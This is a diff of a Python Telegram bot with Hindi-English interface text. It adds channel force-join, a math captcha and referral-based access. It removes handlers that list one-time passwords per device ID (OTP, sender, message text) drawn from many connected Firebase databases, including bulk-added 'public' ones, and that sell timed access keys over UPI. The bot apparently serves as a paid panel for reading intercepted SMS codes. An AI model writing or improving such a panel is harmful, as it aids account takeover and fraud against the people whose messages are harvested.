+            context.user_data.pop("force_join_verified", None)
+            unjoined = await get_unjoined_channels(context.bot, uid)
+            kb = build_dynamic_force_join_keyboard(unjoined)
+            caption = build_forcejoin_caption(user.first_name or "User")
+            if edit_target is not None and update.callback_query:
+                try:
+                    await update.callback_query.edit_message_caption(
+                        caption=_bold_blockquote(caption),
+                        parse_mode="HTML", reply_markup=kb)
+                    return False
+                except Exception:
+                    pass
+            chat_id = (update.effective_chat.id if update.effective_chat
+                       else update.callback_query.message.chat_id)
+            await send_welcome_photo(
+                chat_id=chat_id, first_name=user.first_name or "User",
+                user_id=uid, show_force_join=True,
+                reply_markup=kb, bot=context.bot)
+            return False
+
+        # 3) Captcha
+        if (captcha_enabled and uid not in ADMIN_IDS
+                and uid not in verified_access_users
+                and not context.user_data.get("force_join_verified")):
+            question, answer = _new_math_captcha()
+            context.user_data["force_join_captcha"] = answer
+            captcha_text = _bold_blockquote(
+                f"🔐 𝗩𝗘𝗥𝗜𝗙𝗬 𝗖𝗔𝗣𝗧𝗖𝗛𝗔\n\n"
+                f"🧮 Solve: {question} = ?")
+            if edit_target is not None and update.callback_query:
+                try:
+                    cq = update.callback_query
+                    if getattr(cq.message, "photo", None):
+                        await cq.edit_message_caption(
+                            caption=captcha_text, parse_mode="HTML")
+                    else:
+                        await cq.edit_message_text(
+                            captcha_text, parse_mode="HTML")
+                    return False
+                except Exception:
+                    pass
+            chat_id = (update.effective_chat.id if update.effective_chat
+                       else update.callback_query.message.chat_id)
+            await context.bot.send_message(
+                chat_id=chat_id, text=captcha_text, parse_mode="HTML")
+            return False
+
+    # 4) Access Time Check
+    if uid not in ADMIN_IDS and not has_access(uid):
+        access_msg = _bold_blockquote(
+            "⚠️ 𝗔𝗖𝗖𝗘𝗦𝗦 𝗥𝗘𝗦𝗧𝗥𝗜𝗖𝗧𝗘𝗗\n\n"
+            "🔒 𝗬𝗼𝘂𝗿 𝗮𝗰𝗰𝗲𝘀𝘀 𝗵𝗮𝘀 𝗲𝘅𝗽𝗶𝗿𝗲𝗱.\n\n"
+            "🎁 𝟭 𝗥𝗘𝗙𝗘𝗥 = 𝟯 𝗛𝗢𝗨𝗥𝗦 𝗔𝗖𝗖𝗘𝗦𝗦\n\n"
+            "🔗 𝗬𝗢𝗨𝗥 𝗥𝗘𝗙𝗘𝗥𝗥𝗔𝗟 𝗟𝗜𝗡𝗞 :\n"
+            f"<code>https://t.me/{BOT_USERNAME}?start=ref_{uid}</code>\n\n"
+            "📌 𝗦𝗵𝗮𝗿𝗲 𝘁𝗵𝗶𝘀 𝗹𝗶𝗻𝗸 𝘄𝗶𝘁𝗵 𝗳𝗿𝗶𝗲𝗻𝗱𝘀 𝘁𝗼 𝗴𝗲𝘁 𝗮𝗰𝗰𝗲𝘀𝘀!")
+        if edit_target is not None and update.callback_query:
+            try:
+                cq = update.callback_query
+                if getattr(cq.message, "photo", None):
+                    await cq.edit_message_caption(
+                        caption=access_msg, parse_mode="HTML")
+                else:
+                    await cq.edit_message_text(
+                        access_msg, parse_mode="HTML")
+                return False
+            except Exception:
+                pass
+        if update.effective_message:
+            try:
+                await update.effective_message.reply_text(
+                    access_msg, parse_mode="HTML")
+            except Exception:
+                pass
+        return False
+
+    return True
+
+
+# ============================================================
+# FORCE VERIFY CALLBACK
+# ============================================================
+async def force_verify_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    q = update.callback_query
+    await q.answer()
+    uid = q.from_user.id
+    first_name = q.from_user.first_name or "User"
+
+    if maintenance_mode and uid not in ADMIN_IDS:
+        try:
+            await q.edit_message_caption(
+                caption=_bold_blockquote("🛠️ 𝗠𝗔𝗜𝗡𝗧𝗘𝗡𝗔𝗡𝗖𝗘 𝗠𝗢𝗗𝗘 𝗢𝗡"),
+                parse_mode="HTML")
+        except Exception:
+            pass
+        return
+
+    joined = await check_force_join(context.bot, uid)
+    user_access_state[uid] = joined
+
+    if joined:
+        verified_access_users.discard(uid)
+        context.user_data.pop("force_join_captcha", None)
+        context.user_data.pop("force_join_verified", None)
+        try:
+            await q.answer("✅ All channels joined!")
+        except Exception:
+            pass
+        try:
+            await q.message.delete()
+        except Exception:
+            pass
+        if captcha_enabled and uid not in ADMIN_IDS:
+            question, answer = _new_math_captcha()
+            context.user_data["force_join_captcha"] = answer
+            await context.bot.send_message(
+                chat_id=q.message.chat_id,
+                text=_bold_blockquote(
+                    f"🔐 𝗩𝗘𝗥𝗜𝗙𝗬 𝗖𝗔𝗣𝗧𝗖𝗛𝗔\n\n"
+                    f"🧮 Solve: {question} = ?"),
+                parse_mode="HTML")
         else:
-            lines = [f"📩 <b>All OTPs</b> — <code>{did[:16]}</code>\n{'─'*28}\n"]
-            for i, e in enumerate(otps, 1):
-                lines.append(
-                    f"\n<b>#{i}</b> 🔢 <code>{e['otp']}</code>\n"
-                    f"   📤 {e['sender']}  ⏰ {e['time']}\n"
-                    f"   💬 <i>{e['msg'][:80]}{'…' if len(e['msg'])>80 else ''}</i>")
-            txt = "".join(lines)
-        await q.edit_message_text(
-            txt,
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("◀️ Back", callback_data=f"dev:{esc}:{did}:{page}")
-            ]]),
-            parse_mode="HTML")
+            await _send_main_menu(context, q.message.chat_id, first_name, uid)
+    else:
+        verified_access_users.discard(uid)
+        context.user_data.pop("force_join_captcha", None)
+        unjoined = await get_unjoined_channels(context.bot, uid)
+        try:
+            await q.answer("❌ Join all channels first!", show_alert=True)
+        except Exception:
+            pass
+        kb = build_dynamic_force_join_keyboard(unjoined)
+        try:
+            await q.message.delete()
+        except Exception:
+            pass
+        await send_welcome_photo(
+            chat_id=q.message.chat_id, first_name=first_name,
+            user_id=uid, show_force_join=True,
+            reply_markup=kb, bot=context.bot)
 
-    elif cb == "stats":
-        await q.edit_message_text(txt_stats(), reply_markup=kb_back(), parse_mode="HTML")
 
-    elif cb == "refresh":
-        await q.edit_message_text(
-            "🔄 <b>Syncing with Firebase...</b>\n\n<i>Ek second...</i>", parse_mode="HTML")
-        await refresh_all()
-        await q.edit_message_text(txt_welcome_panel(nm, uid), reply_markup=kb_main(uid),
-                                   parse_mode="HTML")
+# ============================================================
+# MAIN MENU
+# ============================================================
+def connect_inline_kb():
+    return InlineKeyboardMarkup([
+        [styled_button("🎲 𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘 𝗡𝗨𝗠𝗕𝗘𝗥", "generate_number", "success")],
+    ])
 
-    # ── User Panel ───────────────────────────────────────────────────────────
-    elif cb == "user_panel":
-        if is_admin(uid):
-            await q.edit_message_text(txt_welcome_panel(nm, uid), reply_markup=kb_main(uid),
-                                       parse_mode="HTML"); return
-        await q.edit_message_text(txt_user_panel(uid), reply_markup=kb_user_panel(),
-                                   parse_mode="HTML")
 
-    elif cb == "my_key":
-        key = get_key(uid)
-        tl  = time_left_detailed(uid)
-        await q.edit_message_text(
-            f"🔑 <b>Tumhari Permanent Key</b>\n\n"
-            f"<code>{key}</code>\n\n"
-            f"⏱ Access: <b>{tl}</b>\n\n"
-            f"<i>⚠️ Yeh key sirf tumhari hai. Share mat karna.\n"
-            f"Kabhi nahi badlegi.</i>",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("◀️ My Panel", callback_data="user_panel")
-            ]]),
-            parse_mode="HTML")
-
-    elif cb == "buy":
-        plans = data.get("pricing_plans", [])
-        if not plans:
-            await q.edit_message_text(
-                f"💰 Koi plan available nahi hai abhi.\n👑 Contact: {ADMIN_USERNAME}",
-                parse_mode="HTML",
-                reply_markup=InlineKeyboardMarkup([[
-                    InlineKeyboardButton("◀️ KEY SYSTEM", callback_data="user_panel")
-                ]]))
-            return
-        await q.edit_message_text(
-            f"💰 <b>Buy Key — Plans</b>\n{'─'*28}\n\n"
-            f"Niche se apna plan choose karo 👇\n\n"
-            f"<i>Plan pe tap karo — QR, UPI aur details dekhne ke liye.</i>",
-            reply_markup=kb_plans_user(),
-            parse_mode="HTML")
-
-    elif cb.startswith("buy_plan:"):
-        plan_id = cb.split(":", 1)[1]
-        plans   = data.get("pricing_plans", [])
-        plan    = next((p for p in plans if p["id"] == plan_id), None)
-        if not plan:
-            await q.answer("❌ Plan nahi mila!", show_alert=True); return
-        h     = plan["hours"]
-        price = plan["price"]
-        if h >= 720:   dur = f"{int(h//720)} Month ({int(h)}h)"
-        elif h >= 168: dur = f"{int(h//168)} Week ({int(h)}h)"
-        elif h >= 24:  dur = f"{int(h//24)} Din ({int(h)}h)"
-        else:          dur = f"{h}h"
-        exp_if_bought = now_dt() + timedelta(hours=h)
-        exp_str = exp_if_bought.strftime('%d/%m/%Y %H:%M')
-        upi        = data.get("upi_id", "")
-        qr_file_id = data.get("qr_file_id", "")
-        detail_txt = (
-            f"📦 <b>{dur} Plan</b>\n{'─'*28}\n\n"
-            f"⏱ <b>Duration :</b> {int(h)} Hours\n"
-            f"💵 <b>Price    :</b> ₹{price}\n"
-            f"📅 <b>Expiry   :</b> <code>{exp_str}</code>\n\n"
-            f"{'─'*28}\n"
-            + (f"💳 <b>UPI ID:</b> <code>{upi}</code>\n\n" if upi else "")
-            + f"<b>Payment kaise karo?</b>\n"
-              f"1️⃣ UPI se ₹{price} bhejo\n"
-              f"2️⃣ Screenshot lo\n"
-              f"3️⃣ <b>Niche screenshot bhejo 👇</b>\n\n"
-              f"<i>Admin approve karega → Access automatic add ho jaayega!</i>"
+async def _send_main_menu(context, chat_id: int, first_name: str, uid: int):
+    kb = connect_inline_kb()
+    try:
+        await context.bot.send_photo(
+            chat_id=chat_id,
+            photo=WELCOME_IMAGE_URL,
+            caption=_bold_blockquote(build_welcome_caption_joined(first_name, uid)),
+            parse_mode="HTML",
+            reply_markup=kb,
         )
-        kb_detail = InlineKeyboardMarkup([[
-            InlineKeyboardButton("◀️ Plans",   callback_data="buy"),
-            InlineKeyboardButton("🏠 Menu",    callback_data="main_menu"),
-        ]])
-        ctx.user_data["awaiting_payment_screenshot"] = plan_id
-        if qr_file_id:
-            try:
-                await q.message.reply_photo(
-                    photo=qr_file_id, caption=detail_txt,
-                    parse_mode="HTML", reply_markup=kb_detail)
-                await q.message.delete()
-            except:
-                await q.edit_message_text(detail_txt, parse_mode="HTML", reply_markup=kb_detail)
-        else:
-            await q.edit_message_text(detail_txt, parse_mode="HTML", reply_markup=kb_detail)
-
-    elif cb == "refer":
-        bot_info = await ctx.bot.get_me()
-        link = f"https://t.me/{bot_info.username}?start=ref_{uid}"
-        u    = data["users"].get(str(uid), {})
-        refs = u.get("referral_count", 0)
-        rh   = get_referral_hours()
-        await q.edit_message_text(
-            f"👥 <b>Refer & Earn</b>\n\n"
-            f"Har successful referral pe <b>+{rh:.0f} Hour</b> FREE access!\n\n"
-            f"🔗 <b>Tumhara Referral Link:</b>\n<code>{link}</code>\n\n"
-            f"✅ Successful referrals : <b>{refs}</b>\n"
-            f"⏱ Total earned         : <b>{int(refs*rh)}h</b>\n\n"
-            f"<i>Credit tab milega jab dusra banda\n"
-            f"dono channels join kar le aur bot start kare.</i>",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("◀️ My Panel", callback_data="user_panel")
-            ]]),
-            parse_mode="HTML")
-
-    # ══ ADMIN ════════════════════════════════════════════════════════════════
-    elif cb == "admin":
-        if not is_admin(uid): await q.answer("⛔ Access Denied!", show_alert=True); return
-        active = sum(1 for s, u in data["users"].items() if has_access(int(s)))
-        rh = get_referral_hours()
-        await q.edit_message_text(
-            f"👑 <b>Admin Panel</b>\n{'─'*28}\n"
-            f"🟢 Online : <code>{count_online()}</code>   📱 Total  : <code>{count_total()}</code>\n"
-            f"🔑 OTPs   : <code>{count_otps()}</code>     👥 Users  : <code>{len(data['users'])}</code>\n"
-            f"✅ Active : <code>{active}</code>            🔥 DBs    : <code>{len(data['firebase_configs'])}</code>\n"
-            f"🎁 Refer  : <code>{rh:.0f}h</code> per referral\n"
-            f"🕐 Refresh: <code>{last_refresh}</code>",
-            reply_markup=kb_admin(), parse_mode="HTML")
-
-    # Admin: Firebase Management Panel
-    elif cb == "adm_firebase":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        try:
-            await q.edit_message_text(
-                txt_firebase_panel(), reply_markup=kb_firebase(), parse_mode="HTML")
-        except Exception as e:
-            logger.error(f"adm_firebase panel error: {e}")
-            await q.edit_message_text(
-                "❌ <b>Firebase panel load nahi hua.</b>\n\nError log mein hai.",
-                reply_markup=InlineKeyboardMarkup([[
-                    InlineKeyboardButton("🔄 Retry", callback_data="adm_firebase"),
-                    InlineKeyboardButton("◀️ Admin", callback_data="admin"),
-                ]]),
-                parse_mode="HTML")
-
-    # Firebase: Delete — show confirmation first
-    elif cb.startswith("fb_del:"):
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        try:
-            idx = int(cb.split(":")[1])
-        except (IndexError, ValueError):
-            await q.answer("❌ Invalid", show_alert=True); return
-        configs = data["firebase_configs"]
-        if idx < 0 or idx >= len(configs):
-            await q.answer("❌ Firebase nahi mila!", show_alert=True); return
-        if len(configs) <= 1:
-            await q.answer("❌ Kam se kam ek Firebase rakhna zaroori hai!", show_alert=True); return
-        cfg = configs[idx]
-        lb  = cfg["label"]
-        on_c  = _fb_online_count(lb)
-        tot_c = _fb_total_count(lb)
-        key_txt = "🔑 Key Protected" if cfg.get("key") else "🌐 Public"
-        await q.edit_message_text(
-            f"⚠️ <b>Firebase Delete Confirmation</b>\n"
-            f"{'━'*28}\n\n"
-            f"📝 Name   : <b>{lb}</b>\n"
-            f"🌐 URL    : <code>{cfg['url']}</code>\n"
-            f"🔑 Auth   : {key_txt}\n"
-            f"🟢 Online : <code>{on_c}</code>\n"
-            f"📱 Total  : <code>{tot_c}</code>\n\n"
-            f"❗ <b>Isko delete karne ke baad yeh Firebase ka data\n"
-            f"online system se bhi remove ho jaayega.</b>\n\n"
-            f"Kya aap sure hain?",
+    except Exception as exc:
+        logger.warning("welcome image failed, text fallback: %s", exc)
+        await context.bot.send_message(
+            chat_id=chat_id,
+            text=_bold_blockquote(build_welcome_caption_joined(first_name, uid)),
             parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup([
-                [InlineKeyboardButton("✅ Haan, Delete Karo", callback_data=f"fb_del_ok:{idx}")],
-                [InlineKeyboardButton("❌ Cancel",            callback_data="fb_del_cancel")],
-            ]))
+            reply_markup=kb,
+        )
 
-    # Firebase: Delete confirmed
-    elif cb.startswith("fb_del_ok:"):
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        try:
-            idx = int(cb.split(":")[1])
-        except (IndexError, ValueError):
-            await q.answer("❌ Invalid", show_alert=True); return
-        configs = data["firebase_configs"]
-        if idx < 0 or idx >= len(configs):
-            await q.answer("❌ Firebase nahi mila — shayad pehle se delete ho gaya!", show_alert=True)
-            await q.edit_message_text(txt_firebase_panel(), reply_markup=kb_firebase(), parse_mode="HTML")
-            return
-        if len(configs) <= 1:
-            await q.answer("❌ Kam se kam ek Firebase rakhna zaroori hai!", show_alert=True); return
-        removed = configs.pop(idx)
-        save_data(data)
-        lb = removed["label"]
-        device_cache.pop(lb, None)
-        otp_cache.pop(lb, None)
-        fb_last_sync.pop(lb, None)
-        fb_conn_status.pop(lb, None)
-        logger.info(f"🗑 Firebase deleted by admin {uid}: {lb} ({removed['url']})")
-        try:
-            await q.edit_message_text(
-                f"✅ <b>Firebase Deleted!</b>\n\n"
-                f"📝 <b>{lb}</b> hata diya gaya.\n"
-                f"🔥 Remaining DBs: <b>{len(data['firebase_configs'])}</b>",
-                parse_mode="HTML",
-                reply_markup=InlineKeyboardMarkup([[
-                    InlineKeyboardButton("🔥 Firebase List", callback_data="adm_firebase"),
-                    InlineKeyboardButton("◀️ Admin",         callback_data="admin"),
-                ]]))
-        except Exception:
-            pass
 
-    # Firebase: Cancel delete
-    elif cb == "fb_del_cancel":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        await q.edit_message_text(
-            txt_firebase_panel(), reply_markup=kb_firebase(), parse_mode="HTML")
+# ============================================================
+# STYLING HELPERS
+# ============================================================
+def make_blockquote(text: str) -> str:
+    if not text:
+        return text
+    stripped = text.strip()
+    if stripped.startswith("<blockquote>") or stripped.startswith(">"):
+        return text
+    return f"<blockquote>{text}</blockquote>"
 
-    # Firebase: Refresh all and update panel
-    elif cb == "fb_refresh":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        try:
-            await q.edit_message_text(
-                f"🔄 <b>Refreshing all Firebase DBs…</b>\n\n"
-                f"<i>{len(data['firebase_configs'])} databases check ho rahe hain, ek second ruko.</i>",
-                parse_mode="HTML")
-        except Exception:
-            pass
-        async def _safe_refresh(cfg):
-            try:
-                await refresh_firebase(cfg)
-            except Exception as e:
-                fb_conn_status[cfg["label"]] = "error"
-                logger.warning(f"fb_refresh [{cfg['label']}]: {e}")
-        await asyncio.gather(*[_safe_refresh(cfg) for cfg in data["firebase_configs"]])
-        last_refresh = now_dt().strftime("%H:%M:%S")
-        try:
-            await q.edit_message_text(
-                txt_firebase_panel(), reply_markup=kb_firebase(), parse_mode="HTML")
-        except Exception as e:
-            logger.warning(f"fb_refresh panel edit: {e}")
 
-    elif cb == "fb_add":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        await q.edit_message_text(
-            "🔥 <b>Add Firebase — Step 1/2</b>\n\n"
-            "🌐 <b>Firebase Realtime DB URL bhejo:</b>\n\n"
-            "<i>Example:\nhttps://your-project-default-rtdb.firebaseio.com</i>\n\n"
-            "⚠️ <i>Sirf .firebaseio.com URLs accepted hain.</i>",
-            parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("❌ Cancel", callback_data="adm_firebase")
-            ]]))
-        ctx.user_data["fb_step"] = "url"
+def _bold_blockquote(text: str) -> str:
+    if str(text).lstrip().startswith("<blockquote>"):
+        return str(text)
+    raw = str(text)
 
-    elif cb == "fb_bulk_add":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        await q.edit_message_text(
-            "📦 <b>Bulk Firebase Add</b>\n"
-            f"{'─'*28}\n\n"
-            "Sabhi Firebase URLs ek saath paste karo.\n"
-            "Har URL alag line mein — extra text/names OK hain.\n\n"
-            "<b>Format:</b>\n"
-            "<code>https://project1-default-rtdb.firebaseio.com\n"
-            "https://project2-default-rtdb.firebaseio.com\n"
-            "https://meri-app-rtdb.firebaseio.com</code>\n\n"
-            "ℹ️ <i>Ye sab <b>Public</b> Firebase maane jaayenge.</i>\n"
-            "🔄 <i>Duplicates automatically skip honge.</i>\n"
-            "📊 <i>Baad mein summary milegi.</i>",
-            parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("❌ Cancel", callback_data="adm_firebase")
-            ]]))
-        ctx.user_data["fb_step"] = "bulk"
-
-    # Admin: Users
-    elif cb == "adm_users":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        users = data["users"]
-        if not users:
-            txt = "👥 <b>Users</b>\n\nKoi user nahi."
-        else:
-            lines = [f"👥 <b>Users ({len(users)})</b>\n"]
-            for i, (uid_s, u) in enumerate(list(users.items())[:25], 1):
-                tl    = time_left_str(int(uid_s))
-                uname = u.get("username") or u.get("name","?")
-                refs  = u.get("referral_count",0)
-                lines.append(f"{i}. <code>{uid_s}</code> — {uname}\n"
-                              f"   ⏱{tl}  👥{refs}refs\n")
-            txt = "\n".join(lines)
-        await q.edit_message_text(
-            txt,
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("⏱ Add/Ghata Time", callback_data="adm_add_time"),
-                InlineKeyboardButton("◀️ Admin",          callback_data="admin"),
-            ]]),
-            parse_mode="HTML")
-
-    # Admin: Add/Reduce Time
-    elif cb == "adm_add_time":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        await q.edit_message_text(
-            "⏱ <b>User ka Time Add / Ghata karo</b>\n\n"
-            "Format bhejo:\n<code>USER_ID HOURS</code>\n\n"
-            "<b>Time Add karne ke liye:</b>\n"
-            "<code>123456789 24</code>   → 24 ghante add\n"
-            "<code>123456789 168</code>  → 7 din add\n\n"
-            "<b>Time Ghatane ke liye (minus lagao):</b>\n"
-            "<code>123456789 -6</code>   → 6 ghante ghata do\n"
-            "<code>123456789 -24</code>  → 1 din ghata do\n\n"
-            "<i>Negative value se time ghat jayega.</i>",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("❌ Cancel", callback_data="admin")
-            ]]),
-            parse_mode="HTML")
-        ctx.user_data["awaiting_add_time"] = True
-
-    # Admin: Refer Reward Hours
-    elif cb == "adm_refer_hours":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        rh = get_referral_hours()
-        await q.edit_message_text(
-            f"🎁 <b>Referral Reward Setting</b>\n\n"
-            f"Abhi har referral pe milta hai: <b>{rh:.0f} hour</b>\n\n"
-            f"Nayi value bhejo (sirf number):\n"
-            f"<code>1</code>  → 1 hour\n"
-            f"<code>2</code>  → 2 hours\n"
-            f"<code>24</code> → 1 din\n\n"
-            f"<i>0.5 = 30 minutes bhi ho sakta hai.</i>",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("❌ Cancel", callback_data="admin")
-            ]]),
-            parse_mode="HTML")
-        ctx.user_data["awaiting_refer_hours"] = True
-
-    # Admin: Set UPI
-    elif cb == "adm_set_upi":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        upi = data.get("upi_id","") or "Set nahi hai"
-        await q.edit_message_text(
-            f"💳 <b>UPI ID Set Karo</b>\n\n"
-            f"Current UPI: <code>{upi}</code>\n\n"
-            f"Naya UPI ID bhejo:\n"
-            f"<i>(example: yourname@upi)</i>",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("❌ Cancel", callback_data="admin")
-            ]]),
-            parse_mode="HTML")
-        ctx.user_data["awaiting_upi"] = True
-
-    # Admin: Pricing Plans
-    elif cb == "adm_plans":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        await q.edit_message_text("💰 <b>Pricing Plans</b>\n\nYahan plans manage karo:",
-                                   reply_markup=kb_plans_admin(), parse_mode="HTML")
-
-    elif cb.startswith("plan_del:"):
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        idx   = int(cb.split(":")[1])
-        plans = data.get("pricing_plans",[])
-        if 0 <= idx < len(plans):
-            removed = plans.pop(idx); save_data(data)
-            await q.answer(f"✅ Hataya: {removed['label']}", show_alert=True)
-        await q.edit_message_text("💰 <b>Pricing Plans</b>",
-                                   reply_markup=kb_plans_admin(), parse_mode="HTML")
-
-    elif cb == "plan_add":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        await q.edit_message_text(
-            "💰 <b>New Plan — Step 1/2</b>\n\n"
-            "⏱ <b>Kitne hours ka plan hai?</b>\n\n"
-            "Examples:\n"
-            "<code>24</code>   → 1 din\n"
-            "<code>168</code>  → 7 din\n"
-            "<code>720</code>  → 30 din\n"
-            "<code>0.5</code>  → 30 minute",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("❌ Cancel", callback_data="adm_plans")
-            ]]),
-            parse_mode="HTML")
-        ctx.user_data["plan_step"] = "hours"
-
-    # Admin: Broadcast
-    elif cb == "adm_broadcast":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        await q.edit_message_text(
-            f"📢 <b>Broadcast</b>\n\n"
-            f"Jo message bhejni hai type karo.\n"
-            f"<b>{len(data['users'])}</b> users ko jayegi.\n\n"
-            f"<i>Cancel: /start</i>",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("❌ Cancel", callback_data="admin")
-            ]]),
-            parse_mode="HTML")
-        ctx.user_data["awaiting_broadcast"] = True
-
-    # Admin: Approve payment
-    elif cb.startswith("pay_ok:"):
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        pay_id  = cb.split(":", 1)[1]
-        pending = data.get("pending_payments", {})
-        pay     = pending.get(pay_id)
-        if not pay:
-            await q.answer("❌ Request nahi mila!", show_alert=True); return
-        if pay.get("status") != "pending":
-            await q.answer(f"Already {pay.get('status','?')}!", show_alert=True); return
-        target_uid = pay["user_id"]
-        hours      = pay["plan_hours"]
-        add_hours(target_uid, hours)
-        pay["status"] = "approved"
-        save_data(data)
-        new_tl = time_left_detailed(target_uid)
-        try:
-            await q.edit_message_caption(
-                caption=(q.message.caption or "") +
-                        f"\n\n✅ <b>APPROVED</b> — {int(hours)}h add hua\n⏱ {new_tl}",
-                parse_mode="HTML")
-        except: pass
-        try:
-            await q.answer("✅ Approved! User ko access mil gaya.", show_alert=True)
-        except Exception:
-            pass
-        try:
-            await ctx.bot.send_message(
-                target_uid,
-                f"🎉 <b>Payment Approved!</b>\n\n"
-                f"📦 Plan : <b>{pay['plan_label']}</b>\n"
-                f"⏱ Added: <b>{int(hours)} hours</b>\n\n"
-                f"Access: {new_tl}\n\n"
-                f"<i>Bot use karo aur enjoy karo! 🚀</i>",
-                parse_mode="HTML",
-                reply_markup=InlineKeyboardMarkup([[
-                    InlineKeyboardButton("🔑 KEY SYSTEM", callback_data="user_panel")
-                ]]))
-        except: pass
-
-    # Admin: Reject payment
-    elif cb.startswith("pay_no:"):
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        pay_id  = cb.split(":", 1)[1]
-        pending = data.get("pending_payments", {})
-        pay     = pending.get(pay_id)
-        if not pay:
-            await q.answer("❌ Request nahi mila!", show_alert=True); return
-        if pay.get("status") != "pending":
-            await q.answer(f"Already {pay.get('status','?')}!", show_alert=True); return
-        pay["status"] = "rejected"
-        save_data(data)
-        try:
-            await q.edit_message_caption(
-                caption=(q.message.caption or "") + "\n\n❌ <b>REJECTED by admin</b>",
-                parse_mode="HTML")
-        except: pass
-        try:
-            await q.answer("❌ Rejected.", show_alert=True)
-        except Exception:
-            pass
-        try:
-            await ctx.bot.send_message(
-                pay["user_id"],
-                f"❌ <b>Payment Rejected</b>\n\n"
-                f"Tumhara payment verify nahi ho saka.\n\n"
-                f"<b>Kya karo?</b>\n"
-                f"• Sahi screenshot bhejo\n"
-                f"• Admin se contact karo: {ADMIN_USERNAME}\n\n"
-                f"<i>Dobara try karo.</i>",
-                parse_mode="HTML",
-                reply_markup=InlineKeyboardMarkup([[
-                    InlineKeyboardButton("💰 Buy Key", callback_data="buy")
-                ]]))
-        except: pass
-
-    # Admin: Set QR code
-    elif cb == "adm_set_qr":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        qr = data.get("qr_file_id", "")
-        await q.edit_message_text(
-            f"📸 <b>Set QR Code</b>\n\n"
-            f"{'✅ QR set hai (change karne ke liye nayi photo bhejo).' if qr else '⚠️ Abhi koi QR nahi hai.'}\n\n"
-            f"Apna UPI QR code photo bhejo 👇\n"
-            f"<i>(Jo user ko payment ke time dikhega)</i>",
-            parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("❌ Cancel", callback_data="admin")
-            ]]))
-        ctx.user_data["awaiting_qr"] = True
-
-    # Admin: View pending payments
-    elif cb == "adm_pending":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        pending = data.get("pending_payments", {})
-        plist   = [(pid, p) for pid, p in pending.items() if p.get("status") == "pending"]
-        if not plist:
-            await q.edit_message_text(
-                "📋 <b>Pending Payments</b>\n\nKoi pending payment nahi hai. ✅",
-                parse_mode="HTML",
-                reply_markup=InlineKeyboardMarkup([[
-                    InlineKeyboardButton("◀️ Admin", callback_data="admin")
-                ]]))
-            return
-        lines = [f"📋 <b>Pending Payments ({len(plist)})</b>\n"]
-        for pid, p in list(plist)[-10:]:
-            lines.append(
-                f"\n🆔 <code>{pid}</code>\n"
-                f"👤 {p['user_name']} · <code>{p['user_id']}</code>\n"
-                f"📦 {p['plan_label']} — ₹{p['plan_price']}\n"
-                f"🕐 {p['timestamp']}\n")
-        await q.edit_message_text(
-            "".join(lines),
-            parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup([[
-                InlineKeyboardButton("◀️ Admin", callback_data="admin")
-            ]]))
-
-    # Admin: Ban list
-    elif cb == "adm_ban_list":
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        users = data["users"]
-        if not users:
-            await q.edit_message_text(
-                "🚫 <b>Ban / Unban Users</b>\n\nKoi user nahi.",
-                parse_mode="HTML",
-                reply_markup=InlineKeyboardMarkup([[
-                    InlineKeyboardButton("◀️ Admin", callback_data="admin")
-                ]])); return
-        rows = []
-        for uid_s, u in list(users.items())[:20]:
-            banned = u.get("banned", False)
-            uname_  = u.get("username") or u.get("name", "?")
-            label   = f"{'🔴' if banned else '🟢'} {uname_} ({uid_s[-4:]})"
-            action  = "unban" if banned else "ban"
-            rows.append([InlineKeyboardButton(label,
-                         callback_data=f"adm_ban_toggle:{uid_s}:{action}")])
-        rows.append([InlineKeyboardButton("◀️ Admin", callback_data="admin")])
-        await q.edit_message_text(
-            "🚫 <b>Ban / Unban Users</b>\n"
-            f"{'─'*28}\n"
-            "🟢 = Active   🔴 = Banned\n"
-            "<i>Naam pe tap karo ban/unban karne ke liye</i>",
-            parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup(rows))
-
-    # Admin: Ban/Unban toggle
-    elif cb.startswith("adm_ban_toggle:"):
-        if not is_admin(uid): await q.answer("⛔", show_alert=True); return
-        parts   = cb.split(":", 2)
-        tgt_uid = parts[1]
-        action  = parts[2]
-        if tgt_uid not in data["users"]:
-            await q.answer("❌ User nahi mila!", show_alert=True); return
-        data["users"][tgt_uid]["banned"] = (action == "ban")
-        save_data(data)
-        uname_ = (data["users"][tgt_uid].get("username") or
